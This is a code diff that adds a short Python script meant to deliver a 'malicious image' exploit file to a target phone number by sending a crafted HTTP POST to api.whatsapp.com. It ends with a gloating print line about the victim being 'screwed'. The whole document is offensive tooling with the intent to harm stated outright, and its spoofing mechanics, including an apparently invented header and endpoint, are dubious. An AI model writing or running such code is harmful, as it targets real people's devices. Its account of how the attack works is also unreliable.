@@ -1,0 +1,29 @@
+import socket
+import ssl
+
+def spoof_whatsapp_message(target_phone, exploit_file):
+    # Read the malicious image
+    with open(exploit_file,'rb') as f:
+        payload = f.read()
+    
+    # Spoof WhatsApp server
+    context = ssl.SSLContext(ssl.PROTOCOL_TLS_CLIENT)
+    sock = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+    ssl_sock = context.wrap_socket(sock, server_hostname="api.whatsapp.com")
+    
+    ssl_sock.connect(("api.whatsapp.com", 443))
+    # Craft HTTP POST to mimic WhatsApp message
+    message = (
+        f"POST /v1/messages HTTP/1.1\r\n"
+        f"Host: api.whatsapp.com\r\n"
+        f"Content-Type: image/jpeg\r\n"
+        f"Content-Length: {len(payload)}\r\n"
+        f"X-WhatsApp-Target: {target_phone}\r\n"
+        f"\r\n"
+    ).encode() + payload
+    
+    ssl_sock.send(message)
+    ssl_sock.close()
+    print(f"Sent the malicious fucker to {target_phone}. They’re screwed.")
+
+spoof_whatsapp_message("+1234567890","exploit.jpg")
